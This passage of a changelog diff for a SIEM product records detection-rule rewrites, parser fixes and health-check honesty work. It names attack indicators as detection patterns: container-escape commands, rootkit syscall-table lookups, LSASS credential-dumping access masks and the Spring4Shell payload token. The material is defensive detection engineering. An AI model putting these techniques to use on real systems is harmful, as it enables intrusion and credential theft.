+- `server/routes.ts` — the legacy forwarder IDs are redacted from ordinary tenant reads (F-003). `bindplaneAgentId`/`fluentbitAgentId` are the entire credential for two ingest endpoints, and every tenant GET returned them to any authenticated user; admins keep the value, everyone else gets a masked form. This does not fix the underlying design — a path-borne bearer credential should be a hashed header secret — but it closes the disclosure path the audit calls primary without breaking a deployed forwarder.
+
+**Deployment lifecycle (B61-CODE-001)**
+- `drizzle.config.ts` — `maintenance_check_state`, added in 2.1097.0, is registered in `BOOT_CREATED_TABLES`. `tests/deploy-migration-lifecycle.test.ts` already caught this and was **never wired into `.github/workflows/ci.yml`**, which is why the defect shipped past a green CI run. Now wired.
+
+**Not reproduced / not changed**
+- F-011 (route monolith, ~22.8k lines) is an architectural observation, not a defect; splitting the route surface is not a change to make alongside eighteen fixes.
+- The audit's ten suite failures were separately classified by its authors as environment gaps, stale tests or resource-constrained integration runs. Three of them here (`acceptance-e2e`, `cold-start-ddl-race`, `api-coverage`) simply require a real database and pass against one.
+
+**Gates**
+- New: `tests/container-artifact-completeness.test.ts` (25), `tests/ai-acl-fails-closed.test.ts` (35), `tests/siem-evidence-survives-middleware.test.ts` (27), `tests/no-confident-answer-without-data.test.ts` (38). Each verified to fail on reverting any one file it covers.
+- `tests/ai-model-acl.test.ts` updated to the tri-state contract. `tests/security-regression.test.ts` at 3,098 invariants.
+- One gate caught itself: `siem-evidence-survives-middleware` asserted the character-stripping was gone and passed against the COMMENT explaining that it went. Comments are stripped before matching now.
+
+## [2.1099.0] - 2026-08-22
+
+### Thirteen more prose-chain criticals, rewritten on real evidence
+
+Continuing the shape work from 2.1093.0: a "prose chain" is three or more words
+joined by unbounded `.*`, which demands those tokens in that order on one line.
+Measured against the ledger, rules of that shape are 7.3% PROVEN against 78.4%
+for bounded ones. Each of these had never fired:
+
+- **Process Doppelgänging** — the technique IS the NTFS transaction API sequence:
+  `NtCreateTransaction`, a `SEC_IMAGE` section mapped from a transacted file,
+  `NtRollbackTransaction` so nothing ever touched disk.
+- **Kernel rootkits** — `kallsyms_lookup_name("sys_call_table")`, an ftrace or
+  kprobe registration on a syscall, the taint line the kernel prints for an
+  out-of-tree module. The old rule waited for a product to announce a rootkit.
+- **Ivanti Connect Secure** — the auth-bypass traversal and the command-injection
+  endpoint, which the web tier logs verbatim.
+- **CVE-2024-38112** — the `mhtml:` prefix in a `.url` shortcut, which is what
+  forces the retired MSHTML engine to render the page.
+- **Container escape** — `nsenter --target 1`, `/proc/1/root`, a `release_agent`
+  write, the docker socket. Not `docker.*escape.*host.*mining`.
+- **Data staging** — an archiver invoked with a PASSWORD or split-volume flag,
+  which is what separates packing data for egress from the nightly backup that
+  compresses the same directory.
+- Plus **ransom notes**, **skeleton key**, **SAML manipulation**, **AWS role
+  chaining**, **writable hostPath mounts**, **PPL bypass** (the BYOVD driver
+  names, since the driver is the observable), and **Empire's C2 URIs**.
+
+### What the decoys found
+
+- **"LSASS Process Memory Accessed" fired on every handle to lsass.** Its second
+  condition accepted the bare tokens `process access` and `granted access`, and
+  Windows opens a handle to lsass constantly — wininit, svchost, the AV engine,
+  Task Manager drawing a process list. Measured on a benign wininit handle at
+  `GrantedAccess: 0x1000`, it alerted at critical. 0x1000 is
+  PROCESS_QUERY_LIMITED_INFORMATION and cannot read a byte; dumping credentials
+  needs PROCESS_VM_READ. The access mask is the discriminator and the rule now
+  reads it.
+- **A writable-hostPath rule alerting on a read-only mount.** Expressed as a
+  negation rather than a literal `readOnly:false`, because Kubernetes defaults
+  hostPath to read-write — a spec with no `readOnly` key at all is writable, and
+  requiring the literal would miss exactly that case.
+
+### Four rule pairs firing together on 100% of their shared events
+
+Named by the multiplicity bench. Reading their names would not have found any:
+
+| retired | into | why |
+| --- | --- | --- |
+| Container Escape via Host Mount | Writable Host Path Mounted in Container | Same hostPath spec. The survivor is named for what is observed — a writable mount is a precondition for an escape, not an escape. |
+| Antivirus Process Tampering | Security Tool Disabled | A third rule for `sc stop <sensor>`. The split kept is by ACTION: protection stopped here, agent removed in the EDR rule. |
+| Microsoft 365 Admin Role Added via Graph API | Azure Global Administrator Role Assigned | Retired a rule rewritten one release earlier. The Azure rule carries the directory role GUID, so it survives a display-name change. Being newly written is not a reason to survive. |
+| Archive File Created with Unusual Password | Data Staging Before Exfiltration | A strict subset of the rewritten staging rule. |
+
+### An assumption that caught itself
+
+Merging the AV rules took the pattern to 630 characters, past the seeder's
+500-char shape gate — which drops the condition silently and ships the rule
+enabled and dead. The obvious fix, splitting verb and target into two AND-ed
+conditions, made `net stop spooler` raise a critical: the line came from **Sysmon**,
+and `sysmon` is in the product list. With verb and product in separate conditions
+the REPORTING product reads exactly like the TARGETED one. The proximity bound
+was load-bearing.
+
+Fitting inside the cap therefore meant cutting vendors, and the candidates were
+veeam / acronis / commvault — dropped on the reasoning that six backup rules
+already owned that ground. **They did not.** All six detect backup DESTRUCTION —
+a repository deleted, a snapshot purged, a job removed — and none of them saw a
+backup SERVICE being stopped, which is what ransomware does first. A pre-existing
+scenario went red and said so before it shipped.
+
+The fix replaced a dead rule rather than adding one: "Backup Job Disabled or
+Deleted" was itself a prose chain that had never fired, so it was rewritten to
+cover the service-stop case and renamed **"Backup Service or Job Disabled or
+Deleted"** for the ground it now holds.
+
+### Gates
+
+Two invariants were repointed by BEHAVIOUR rather than spelling. One pinned the
+literal strings `csfalcon` and `msmpeng` in the rule source, and failed the
+moment the vendor list was compressed to `ms(mpeng|sense)` to fit the shape cap —
+even though the rule still matches MsMpEng perfectly. It now compiles the pattern
+and feeds it the command lines an attacker runs. The apply tooling also gained a
+pre-write length check, having twice now written an over-length pattern that both
+tsc and the type system were happy with.
+
+**efficacy 680/680** (floor 636, was 656) · **false positives 0.00%** ·
+**multiplicity 1.44** with detected coverage 588 → 630 · every shipped rule
+reachable · no rule fires on the state it protects · security regression **3,099**
+· repo-integrity 14 · README claims 21 · tsc clean. PROVEN 490 → 499, UNTESTED
+1,048 → 1,034, critical UNTESTED 269 → 255. Prose-chain ratchet 1,024 → 1,007.
+
+## [2.1098.0] - 2026-08-22
+
+### Fixed
+
+- **Abnormal Security's gate required a field the product never sends.** Its Threat Log has no `severity`; it grades an attack by `attackType` and `attackedParty`. So a documented BEC — `threatId` and `attackType` both present — failed the gate and fell through to the Office 365 message-trace path, which accepts any record carrying a sender or a recipient. An auto-remediated Billing Account Update Fraud against a VIP was filed as a plain message trace at `info`, under a different vendor's name, with the attack type, the impersonated party, the sender address and the remediation all discarded. With no severity word to read, the level is now graded the way Abnormal itself does.
+- **Artifactory's pipe-delimited access log was unhandled.** The product ships two formats and only the space-delimited `request.log` shape was read. `artifactory-access.log` is `timestamp|trace|ACTION|user/ip|repo:path|size`, so on the format most deployments forward the user and the artifact were both empty and the message rendered as "download  by ".
+- **A refused AMQP login had no principal and no verdict.** RabbitMQ writes its own fixed sentence — "PLAIN login refused: user 'guest' - invalid credentials" — and none of the generic extractors speak it: there is no `src=`, no `user=`, no `msg=`. The one AMQP line that is an authentication decision arrived at `info`, after the broker had already written `[error]`.
+- **Grafana named no account.** It states the account being tried in `login=` and the peer in `remote_addr=`, and neither was read, so "Invalid username or password" arrived with no principal — every field a brute-force rule needs, absent.
+- **Snyk's webhook payload had no parser.** `{project, newIssues:[{issueData:{…}}]}` is what a SIEM actually receives; the existing parser handles the flat API issue object and the two shapes are disjoint. A CRITICAL prototype-pollution CVE at CVSS 9.8 with `exploitMaturity: "mature"` — a working public exploit — reached the generic JSON fallback at `info`. It renders no action: a scanner reports, and permits and denies nothing.
+
+### Gates
+
+- parser-universe block **3ch**, eighteen assertions. Each fix fails on revert and none crashes. The block pins what the changes must not cost: an Abnormal record that *does* carry a severity still reads it and a low-severity spam stays low, a Grafana health check is still not an authentication decision, a low Snyk finding stays low, and the flat Snyk API issue object still parses.
+- Ledger: **197 fixed, 2 open**.
+
+## [2.1097.0] - 2026-08-22
+
+### Build 60 audit — operational-readiness reporting, SOC-handoff context, and deployment-model onboarding
+
+**System Health told the truth about alerts and nothing about health (critical, raised twice)**
+- `server/maintenanceMonitor.ts` — status vocabulary extended with `not_verified`: a capability expected on this deployment that has never been demonstrated. It is non-alerting (a first-day install is not broken) and is never reported as healthy, which is the distinction the audit asked for and the file did not have.
+- Ingestion is `not_verified` until a real event has been ingested, and again if nothing has arrived in 24 h; a quiet install with a recent event still reads OK, so low volume is not a false alarm, and a genuine stall is still a warning.
+- AI health is `disabled` with no enabled model, `not_verified` with a model that has never been called, and only OK on measured inferences — zero-of-zero-errored is no longer a pass.
+- Backups are `not_verified` until one exists ("recovery is undemonstrated"), rather than OK for having no failed backup to find.
+- An unset `SSL_CERT_PATH` is `disabled` and says so — this platform then terminates no TLS and cannot vouch for an upstream terminator. A set-but-missing certificate is still critical.
+- The license probe's `catch` returned `ok` with `probe skipped: …` — the last survivor of the false-OK pattern every sibling probe was moved off. Now `unknown`.
+- New `maintenance_check_state` table records the last result of every probe, alerting or not, and `GET /api/maintenance-alerts/config` ships it. A check that has not run yet reports `not_verified`, so a page loaded inside the 90-second first-run window cannot show green. Muting a check drops its state instead of freezing a stale reading as fact.
+- `client/src/pages/system-health.tsx` — per-check status comes from the measurement (an open alert still wins), with distinct badges for Verified / Not verified / Not configured / Check failed. The banner reads "All checks verified" only when every enabled check is, otherwise names how many are not, and states that service health is not a go-live gate. "Run checks now" refetches the statuses.
+
+**A critical offense reached the analyst at 0/100, category "other", no IOCs, no MITRE (P0)**
+- `server/realtimePipeline.ts` — the compiled correlation rule now carries `mitreTechniqueIds` and the alert INSERT writes them. The column is populated across the shipped rule library and `alerts` has always had a matching column; nothing connected them, which is why correlation offenses showed no techniques, no kill-chain stage (tactics are derived from exactly that field) and a structurally depressed SmartScore.
+- Offenses are seeded with `seedRiskScore(severity)` at creation — the same base term SmartScore uses, so it is a floor refined upward with evidence, not a rival number. Previously the column default 0 stood until a best-effort sweep over offenses touched in the last five minutes happened to catch it.
+- `server/alertStitchingEngine.ts` — that sweep now also picks up any open offense still at an unscored 0, newest-first and equally bounded, so missing the window once is no longer permanent.
+- `canonicalAlertCategory()` maps a rule's detection category onto the `alerts.category` enum, and the offense keeps the rule's specific category. The alert row's hard-coded `"other"` had already been routed around for SOAR triggers; the offense path was missed, so every correlation offense was filed as "other".
+- IOCs in the triggering evidence are counted at creation with the same extractor the stitcher uses — only stitched offenses ever had `ioc_count` bumped.
+
+**Natural-language search reported zero matches beside three rendered rows (P1)**
+- `server/searchConsistency.ts` — `servesFallback` changes the sentence for the surface that REPLACES the rows: the zero is attributed to the executed query by name, and the rows on screen are named as evidence-store matches. The structured ExQL surfaces, which really do display a zero, keep their original accurate wording.
+- `client/src/pages/log-search.tsx` — the page now reads `hotStoreFallback` and `fallbackReason` (sent since B50-UI-002 and ignored), rendering a dedicated banner, labelling the count "Evidence-Store Matches", and telling the analyst to retry only when indexing lag is the actual cause.
+
+**Onboarding asked an internal SOC how many clients it has (P2)**
+- `client/src/pages/onboarding.tsx` — the wizard follows the industry already chosen. A managed service provider is unchanged; an internal or public-sector SOC gets "Monitored Business Units" with "Single organization — no external clients", organisation-worded headings and placeholders, and copy that no longer promises to connect clients it does not have.
+
+**The front door, again**
+- `README.md`, `docs/DESIGN-PARTNERS.md`, `docs/SUPPORTED_LOG_SOURCES.md` — the previous release corrected the headline and three body counts and left six more: the opening "In the box" paragraph, the Works Day One bullet, two architecture-diagram labels, the Out-of-Box Detection heading, the Log Parser Coverage paragraph, and both docs files. All corrected to 3,879 parsers / 1,492 correlation rules / 1,583 detection rules / 49 cloud rules / 52 playbooks / 5 builder templates.
+- `tests/readme-claims-match-source.test.ts` now SWEEPS every claim across the three files rather than naming individual lines — a per-line gate is a list that must itself be maintained. It matches thousands-grouped figures and `N+` floors only, so changelog tallies ("15 parsers added") do not trip it.
+
+**Merge with 2.1095.0**
+- That release reached the same first-run finding from the Build 59 side and made "never ingested" `unknown` (which reconcile escalates to an alerting warning) and the unset-`SSL_CERT_PATH` message honest while leaving it `ok`. The merged form keeps the finer vocabulary — `not_verified` is non-alerting because a first-day install is not an incident to page an operator about, and `disabled` is not a green tile no matter how carefully the sentence beneath it is worded — and keeps that release's cheap-query shape: the extra evidence query runs only when the ten-minute window is empty. `tests/first-run-claims.test.ts` is reconciled to the merged design rather than reverted, and gained the UI half it did not have.
+- The merged README's four "1,560 correlation rules" claims were the detection total (1,480 correlation + 49 cloud + 31 AI/MCP); the new sweep found them immediately.
+
+**Gates**
+- New: `tests/health-status-truthfulness.test.ts` (46), `tests/offense-triage-context.test.ts` (59), `tests/search-fallback-result-mode.test.ts` (17), `tests/onboarding-deployment-model.test.ts` (21). Each verified to fail on reverting any one of the files it covers.
+- `tests/security-regression.test.ts` — the ClickHouse `disabled` invariant accepted only one expression shape and broke on the refactor; it now accepts either shape while requiring the same thing, and gained the missing half: a non-alerting status must not render as a green OK. Verified to still fail when the UI regresses. 3,094 invariants.
+- `tests/rule-ledger-baseline-freshness.test.ts` — the freshness bound was `out-of-box + cloud`, omitting the AI/MCP pack that seeds into the same table and that the ledger tool measures. The bound was therefore smaller than the thing it bounded: a correctly-regenerated baseline read as rules "retired", and the only way to go green was to regenerate against a database missing that pack — silently dropping its rules from the ledger. A bound that can be met by measuring less is not a bound. Baseline regenerated against a fully seeded library (1,539 measured of 1,560; 489 PROVEN, 1,048 UNTESTED, 0 NOISY, 0 DEAD).
+- Repaired two more gates that had been red on main against correct code: `tests/audit-durable-store.test.ts` (its 1,600-char window stopped short of the catch once the AUDIT-001 attribution fallbacks were added, and it pinned a literal that became a named local) and `tests/extraction-depth.test.ts` (asserted `labels === undefined` after the normalizer grew a second, raw-text-independent label tier; now asserts the residual harvest specifically). `tests/parser-count-consistency.test.ts` is green with the README corrections.
+
+## [2.1096.0] - 2026-08-22
+
+### Fixed
+
+- **The license probe reported green when it could not check.** Its catch block
+  returned `status: "ok"` with `message: "probe skipped: …"` — the same false-OK
+  five sibling probes were fixed for, missed because that sweep matched the
+  wording `probe error:`. It now returns `unknown`, which reconcile surfaces at
+  warning. A fresh unlicensed install is unaffected: `getActiveLicense` handles
+  a missing/absent license without throwing, and the ok path names that case
+  explicitly. `server/maintenanceMonitor.ts`
+
+### Changed
+
+- **`tests/health-and-index-integrity.test.ts` reads the invariant instead of a
+  count.** It asserted `status: "unknown"` appeared exactly five times in
+  `maintenanceMonitor.ts`, so a probe that legitimately gained a sixth turned it
+  red without anything being wrong. It now parses the catch blocks inside
+  `PROBES` and asserts that none of them answers `ok` — which is the property
+  the section is named for, holds for any number of probes, and is what found
+  the license defect above.
+
+### Notes
+
+- The full suite (664 tests) was run against a live Postgres 16 instance. 652
+  passed. Of the 12 failures: one was the count assertion above; six reproduce
+  identically on the pre-merge commit and are pre-existing (`audit-durable-store`,
+  `b47-tenant-scoped-fetch`, `backup-truncation-surfacing`, `extraction-depth`,
+  `parser-drops-detection-subject`, `rule-ledger-baseline-freshness`); three
+  (`api-coverage`, `integration-http`, `threat-map-stream-tenant-scope`) require
+  `npm run build` first and pass once `dist/index.js` exists; and two
+  (`logger-concurrent-rotation`, `apt-alias-consolidation`) pass when run
+  individually and failed only under the suite's parallel load.
+
+## [2.1095.0] - 2026-08-22
+
+### Fixed — the product asserting what it has not verified
+
+- **Onboarding no longer certifies production readiness.** The launch step's
+  unconditional "Your ExSIEM platform is ready for production use" is replaced
+  by what the wizard actually did — record an organisation profile — plus the
+  four conditions that make a platform operational (a log source that has
+  delivered events, an alert channel that has passed a send test, an AI model
+  that has answered, a completed backup), each linked to the page that verifies
+  it. `client/src/pages/onboarding.tsx`
+
+- **Both exits from the final step now record it.** The footer *Launch ExSIEM*
+  button was fixed in 2.1077.0; the *Go to Dashboard* button inside the step
+  body was still `window.location.href = "/"`, leaving onboarding at 7 of 8 for
+  anyone who used it. Both run the same completion handler and are disabled
+  while it is in flight.
+
+- **Investigation reports record which engine wrote them.** `analysisSource`
+  (`model` | `rule-based`), `analysisModel`, and `evidenceScope`
+  (`logWindow`, `indicatorsChecked`) are set from whether `runAIAnalysis`
+  returned a result, persisted with the report, and rendered on the offense
+  page. The offense panel is titled "Threat Investigation" and its pre-run copy
+  no longer promises AI analysis on an install that may have no model.
+  `server/autonomousInvestigator.ts`, `client/src/pages/offense-detail.tsx`
+
+- **"Never ingested" is no longer reported as OK.** The ingestion probe warned
+  only on `p >= 10 && c === 0` — ingestion that had been running and stopped —
+  so a platform that had never received an event was green. It now distinguishes
+  never-ingested (`unknown`, surfaced at warning by reconcile) from quiet.
+  `server/maintenanceMonitor.ts`
+
+- **The notification step says what it does.** "Configure how your team receives
+  security alerts" over four checkboxes that create no channel, name no
+  recipient and send no test is now labelled as a preference recorded for later
+  setup, linking to the page that configures delivery.
+
+- **The TLS probe states its assumption.** An unset `SSL_CERT_PATH` reported
+  "TLS terminated externally" as fact; it now says the process is not
+  terminating TLS and that upstream termination is assumed, not verified. The
+  status is unchanged — the probe cannot see a reverse proxy from inside the
+  process — and a set-but-missing certificate remains critical.
+
+### Added
+
+- `docs/FIRST_RUN_BACKLOG.md` — the five design items from the same review
+  (readiness state model, source activation guidance, demo mode, MSSP wording
+  and a single-organisation path, applying the wizard's answers to real
+  configuration, team/MFA on first run, navigation friction), with the
+  reviewer's rationale and current status, plus the two claims that did not
+  reproduce and why.
+
+- `tests/first-run-claims.test.ts` — CI-wired. Pins the report's provenance
+  fields as declared *and populated from the real call*, the client's rendering
+  of both branches, the ingestion probe's never-ingested state and its
+  reachability before the ok return, and the TLS wording. Two new sections in
+  `tests/onboarding-progress-persistence.test.ts` cover the second exit path and
+  the readiness claim. All six invariants were reintroduced as defects and shown
+  red, then restored.
+
+## [2.1094.0] - 2026-08-22
+
+### Fixed
+
+- **Sophos XG's message was two words.** "Firewall Deny", for a denied inbound RDP attempt from Russia. Both endpoints, the protocol, the interface, the rule id and the source country were already parsed or one match away, and none was shown. `R1` is Sophos' spelling of "no country" for a private address and is not reported as one.
+- **Snort 3 printed its classification twice.** Its syslog output omits the `[**]` markers, so the message capture runs all the way to `{PROTO}` and already contains the bracketed `[Classification: …]` — which the separately-extracted value was then appended to.
+- **PingFederate's own default log had no parser.** Only the JSON shape was handled, and `audit.log` is what the product writes; the JSON form exists where someone has configured a structured appender. A FAILED SSO assertion for a named subject, from a named address, against a named service provider, reached generic syslog with no user, no verdict and no level. The gate requires `subject` AND `status`, so a line that merely mentions the product is not claimed.
+- **InsightIDR had no parser.** Its alerts reached the generic JSON fallback and its own `priority` — the whole of its triage — went unread. It renders no action: a detection product REPORTS, and naming an allow/deny would state an enforcement decision InsightIDR never made. Its `disposition` is the analyst's verdict rather than the product's, so it is reported as what it is instead of being promoted to the action column.
+
+### Gates
+
+- parser-universe block **3cg**, fourteen assertions. Each fix fails on revert and none crashes. The block pins what the additions must not cost: Sophos' `R1` placeholder is still not a country, a successful PingFederate assertion is still not a failure, a line merely mentioning PingFederate is still not an audit record, and an InsightIDR `LOW` is still low.
+- Ledger: **192 fixed, 2 open**.
+
+## [2.1093.0] - 2026-08-22
+
+### Why the rules were not matching real events
+
+The single best predictor of a rule that has never fired turns out to be its
+SHAPE. Measured across the whole library against the verification ledger:
+
+| shape | rules | PROVEN |
+| --- | --- | --- |
+| bounded (`[^\n]{0,40}` and friends) | 482 | **78.4%** |
+| one or two `.*` bridges | 60 | 41.7% |
+| prose chain (3+ tokens joined by `.*`) | 1,026 | **7.3%** |
+
+**941 of the 1,059 rules the ledger calls UNTESTED are prose chains.** A prose
+chain demands its tokens in that ORDER on one line, and real vendor output almost
+never obliges — CloudTrail writes `"eventName":"UpdateFunctionCode"`, not
+`lambda.*function.*code.*inject`. Several were the rule's own title spelled as a
+regex: `known.*malware.*hash.*executed`.
+
+Invariant **852** now counts them from source and ratchets the total downward:
+the backlog may shrink, never grow. It is a ratchet rather than a ban because
+failing a thousand rules today would help nobody, and a second assertion keeps
+the ceiling from drifting above the real number — which is exactly how the
+README's counts went wrong.
+
+### Eleven criticals rewritten on real evidence
+
+Each had never fired. Each is now PROVEN, with the vendor line in the corpus:
+
+- **Zerologon** — a DC writes 4742 (computer account changed) from an ANONYMOUS
+  LOGON, or the Netlogon RPC calls the exploit makes. It does not write
+  "Zerologon" next to "detect".
+- **PrintNightmare** — the spooler's own `PrintService/Admin` event **808**, "the
+  print spooler failed to load a plug-in module".
+- **Spring4Shell** — the payload IS the signature, plain and URL-encoded, in an
+  ordinary web access log. The old branch wanted `class.module.classLoader` AND
+  the word "exploit"; an attacker's request says the first and never the second.
+- **EDR tampering**, **known-malware hash**, **Metasploit**, **GitHub Actions
+  secret exfiltration**, **TeamCity CVE-2024-27198**, **GCP over-permissive IAM**,
+  **M365 admin role via Graph**, and **Modbus writes**.
+
+### What the decoys found
+
+Writing a benign line for each rewrite found more defects than the rewrites did.
+
+- **A three-way Zerologon cluster.** A WSUS record — `KB4565351 applied to dc03,
+  remediates CVE-2020-1472` — raised two criticals. Naming a CVE is what patch
+  reporting does all day.
+- **Two ICS rules firing on normal plant operation.** "ICS Protocol Command
+  Injection" and "OT Protocol Anomaly Detected" both alerted at critical on an
+  in-baseline `WRITE_SINGLE_COIL`. A Modbus write is what the protocol is FOR;
+  a plant performs thousands a day. The protocol codes are now condition one and
+  the monitor's own judgement about the SOURCE is condition two.
+- **A rule blaming the wrong vendor.** "Carbon Black/CrowdStrike Sensor Disabled"
+  carried two vendor-agnostic branches, so a Microsoft Defender 5001 raised an
+  alert headed with two products that were not involved — sending the analyst to
+  a console with nothing in it.
+- **A rule named for a check it never performed.** "Exploitation Framework
+  Detected Without Authorized Change" consults no change calendar. Renamed.
+- **Two corpora asserting opposite verdicts on the same evidence.** Two Modbus
+  attack scenarios claimed an "unexpected master" while carrying no evidence of
+  one, and the benign corpus held a near-identical write labelled CLEAN. The rule
+  could satisfy both only by firing on every write in the plant, which it did.
+
+### An engine defect: every `not_regex` was unreliable
+
+A positive regex on `message` is matched against the message **and the raw line**;
+`not_regex` read the parsed `message` alone. So a rule could match a token that
+exists only in the raw line, and the suppression written directly beside it could
+not see that token. Every negation in the library was affected in the same silent
+way — the threat-feed exclusions, the awareness-training decoys, the
+approved-engagement exclusions — and the asymmetry made them untestable by
+reading, because the pattern sits right there next to the positive and looks like
+it applies.
+
+Found by measurement, not by inspection: a ServiceNow change record approving a
+pen test kept raising two alerts while its `not_regex` matched the text by hand.
+Negations now read the same surface positives read.
+
+### "Unauthorised" is spelled with an s outside the US
+
+`unauthorised` — the spelling a UK, Australian or NZ vendor configuration writes —
+matched nothing. 477 occurrences of the `-ize` spellings were in regex values; 245
+were rewritten to `authori[sz]ed` and friends, widening each by exactly one letter
+and creating no new word. Found because an IEC-104 scenario reading "from an
+unauthorised address" stopped matching.
+
+### Nine duplicates retired
+
+Spring4Shell (two rules, one CVE, two packs) · PrintNightmare (two) · Metasploit
+(three, across three packs, all firing together) · Zerologon (three) · Modbus
+writes folded into the multi-protocol rule · and "Security Agent Uninstall
+Detected" **withdrawn** rather than renamed, once checking the neighbourhood
+showed T1562.001 already had five rules covering it.
+
+**Gates:** efficacy 656/656 (floor 636) · false positives 0.00% · multiplicity
+mean 1.44 with detected coverage up 588 → 608 · every shipped rule reachable · no
+rule fires on the state it protects · no rule needs a verdict word on every branch
+· security regression 3,096 · repo-integrity 14 · README claims 19 · tsc clean.
+PROVEN 486 → 490, UNTESTED 1,059 → 1,048 (68.1%), critical UNTESTED 280 → 269.
+
+## [2.1092.0] - 2026-08-22
+
+### A rule nobody wrote down
+
+The standing instruction is simple — when something changes, the README changes with
+it. The problem was never agreeing with it; it was that nothing in the tree said so.
+There was no `CLAUDE.md`, no `.claude/` directory, and `CONTRIBUTING.md` never mentioned
+the README once. Several Claude sessions work on this repo simultaneously (three
+session IDs in a week of `git log`, cutting releases minutes apart), and none of them
+could inherit an intention from the others.
+
+The evidence is one-sided. The README surfaces written by `tools/release-notes.mjs` —
+the version line, the "Latest" banner — have never drifted. Every surface a person had
+to remember has:
+
+| Setting | Where it landed | Where it did not |
+|---|---|---|
+| `BACKUP_DIR` | `.env.example`, reference, GETTING_STARTED | README — whose from-source path is the one that breaks without it |
+| `PUBLIC_BASE_URL` | `.env.example`, reference | every install guide |
+| `FIELD_ENCRYPTION_KEY` | `.env.example` under `── Required ──` | every install guide *and* the reference |
+
+This is the third time this repo has learned the same thing. The supply-chain
+release-age window and the pnpm build-script policy both "lived in the auditor's
+environment, not here", and both were fixed by writing the policy into the repo where
+tooling could enforce it. A rule kept in someone's head is the one that drifts.
+
+### Written down
+
+`CLAUDE.md` at the root now carries the working agreements, README rule first: a change
+touching install steps, environment variables, first-run behaviour or a user-visible
+feature updates README **in the same commit**. Alongside it: which document owns what
+(README points, `docs/CONFIGURATION.md` holds the detail — duplicating it is precisely
+how these three drifted apart), never hand-editing the release surfaces, showing every
+new gate fail before trusting it, and testing both package managers because a policy
+declared for one is not a policy for the other.
+
+Every section is something that already went wrong here. None of it is general advice.
+
+### Gated
+
+`tests/first-run-docs-coverage.test.ts` enforces the part that can be enforced. A
+section header in `.env.example` tagged `[first-run]` declares "an operator must decide
+this before the product is useful"; every variable that section names must appear in
+`README.md`, `GETTING_STARTED.md` and `DEPLOYMENT.md`, and have an entry in
+`docs/CONFIGURATION.md`. One tag at the source of truth, four documents held to it —
+and the commented `# NAME=` form counts, because a setting is no less required for
+being shipped commented out, which is exactly the form both missing ones had.
+
+Verified in both directions, per this repo's own rule that a gate which cannot fail is
+decoration: removing README's `PUBLIC_BASE_URL` reference fails the suite naming the
+setting and the file, and untagging a section stops it being demanded.
+
+It found five gaps on its first run, all opposite in direction to the last release's —
+documents missing what README had. The substantive one is `FIELD_ENCRYPTION_KEY`. It is
+listed under `── Required ──` and appeared in no install guide and no reference entry:
+GETTING_STARTED's from-source path said "fill in DATABASE_URL and SESSION_SECRET" and
+stopped. It anchors four things — stored federated-search credentials, forensic-export
+HMACs, signed agent action dispatch, and the audit-trail seal chain — and each falls
+back to `SESSION_SECRET`, so an operator who never set it is sharing one key across
+unrelated trust domains and will silently invalidate every existing forensic signature
+and audit seal the day they rotate their session secret. Now documented in all three
+guides and the reference, with what it protects and why it wants its own key.
+
+`CONTRIBUTING.md` carries the same rule for human contributors, and the gate runs in
+CI's security-gate job.
+
+### The sibling gate
+
+`tests/readme-claims-match-source.test.ts` arrived from another session while this was
+in flight, checking README's headline counts against the sources the seeders use — and
+finding the SOAR playbook figure overstated roughly sevenfold. Same rule approached from
+the other side: that one keeps README's claims true, this one keeps its coverage
+complete. `CLAUDE.md` names both, so the next session finds them together.
+
+## [2.1091.0] - 2026-08-22
+
+### The rule count: four seeders, two audits, neither right
+
+README.md advertised "1,802+ detection rules" long after duplicate retirement had
+moved the real figure. Both this branch and `main` independently audited it, and
+the merge conflicted on the banner line — `main` said 1,579, this branch 1,547.
+
+Neither was the shipped count. Four modules seed detection content:
+
+| module | seeds into | count |
+| --- | --- | --- |
+| `outOfBoxRules.ts` | `correlation_rules` | 1,488 |
+| `cloudDetectionRules.ts` | `correlation_rules` | 49 |
+| `aiSecurityRules.ts` | `correlation_rules` | 31 |
+| `outOfBoxAgentRules.ts` | `agent_detection_rules` | 42 |
+
+`main`'s gate summed the first, second and **fourth**: it counted 42 endpoint
+rules that never reach the correlation engine and omitted the 31 AI/MCP rules
+that do. This branch's invariant 851 pinned the docs to the verification
+ledger — a record of what has been *proven*, not a manifest of what *ships* —
+which lagged the library by 12 rules and had no knowledge of the agent set. The
+two errors nearly cancelled (1,579 against 1,568), which is precisely why neither
+audit noticed it was measuring the wrong thing.
+
+Verified against a freshly seeded tenant rather than asserted: `default` holds
+exactly **1,568** distinct correlation rules, with no name collisions across the
+three sources.
+
+- `tests/readme-claims-match-source.test.ts` now resolves the out-of-box library
+  through `resolveRuleLibrary` + `isSafeRegexShape` — the seeder's own path, so
+  merged rules and shape-gate-dropped conditions are not counted as shipped —
+  adds `aiSecurityRules`, and reports the agent rules under their own heading,
+  since they run on the endpoint rather than over the log stream.
+- The headline no longer lists cloud rules as a separate `·` item. Those 49 are
+  *inside* the 1,568, and a reader adds up whatever sits beside a dot; each
+  figure being individually true makes it harder to spot than "1,802+". The gate
+  now checks for that absence.
+- The body states both the shipped count and what a fresh install actually runs:
+  **1,547 enabled, 21 switched off**. A sequence rule like "Recon Followed by
+  Exploitation Attempt", or an Azure sign-in-location rule, is noise until it is
+  tuned to one estate — and quoting only the larger number is the same flattery
+  in a subtler form. Both figures are computed from source and gated.
+- Invariant 851 is **retired in place** with its reasoning intact rather than
+  reused, so a reader who finds the number in an old release note lands on the
+  explanation instead of an unrelated check.
+- Six stale figures corrected across README.md and docs/DESIGN-PARTNERS.md:
+  3,903 parsers → 3,879, the rule counts, and "400+ SOAR playbooks" → 52.
+
+### Rules
+
+Six critical rules nothing had ever reached, rewritten on real evidence: etcd
+unauthorized access (`etcdctl` without certs, `client-cert-auth=false`, a direct
+read of `/registry/secrets`), Lazarus, legal DMS bulk export, eBPF rootkits (the
+loader path, not the word "rootkit"), PAM backdoors, LockBit lateral spread.
+
+Five duplicates retired, including a three-way Lazarus cluster that split one
+actor across two verticals plus a general rule, and a **third** `/etc/passwd`
+rule — its name differed by the word "Linux", so the collision audit scored it
+0.75 and it was judged possibly-distinct two releases ago. It is not.
+
+Two decoys written for this batch caught three rules reading a catalogue as an
+event. `\bLazarus\b` in the APT rule fired on an HR record for a new starter
+named Lazarus Chen. And a threat feed being *loaded* lists every family it
+carries: `misp: feed update, 4211 indicators loaded including lockbit hashes`
+raised both "Ransomware Indicator" and "Connection to Known Malware C2
+Infrastructure" — the latter because its MISP branch matched the word
+"indicator" rather than a match verb. The family names stay bare in the
+ransomware rule, because a feed line is not distinguishable by looking at the
